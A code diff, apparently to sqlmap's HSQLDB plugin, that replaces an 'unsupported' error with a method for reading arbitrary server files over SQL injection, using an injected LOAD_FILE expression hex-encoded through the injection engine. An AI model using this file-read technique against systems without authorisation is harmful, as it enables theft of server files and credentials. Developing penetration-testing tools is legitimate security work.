@@ -9,15 +9,22 @@ from lib.core.common import randomStr
 from lib.core.data import kb
 from lib.core.data import logger
 from lib.core.decorators import stackedmethod
+from lib.core.enums import CHARSET_TYPE
 from lib.core.enums import PLACE
 from lib.request import inject
-from lib.core.exception import SqlmapUnsupportedFeatureException
 from plugins.generic.filesystem import Filesystem as GenericFilesystem
 
 class Filesystem(GenericFilesystem):
-    def readFile(self, remoteFile):
-        errMsg = "on HSQLDB it is not possible to read files"
-        raise SqlmapUnsupportedFeatureException(errMsg)
+    def nonStackedReadFile(self, remoteFile):
+        if not kb.bruteMode:
+            infoMsg = "fetching file: '%s'" % remoteFile
+            logger.info(infoMsg)
+
+        # NOTE: works in a plain SELECT (HSQLDB >= 2.7 or a file-based database with 'textdb.allow_full_path')
+        return inject.getValue("RAWTOHEX(CAST(LOAD_FILE('%s') AS VARBINARY(16777216)))" % remoteFile, charsetType=CHARSET_TYPE.HEXADECIMAL)
+
+    def stackedReadFile(self, remoteFile):
+        return self.nonStackedReadFile(remoteFile)
 
     @stackedmethod
     def stackedWriteFile(self, localFile, remoteFile, fileType=None, forceCheck=False):
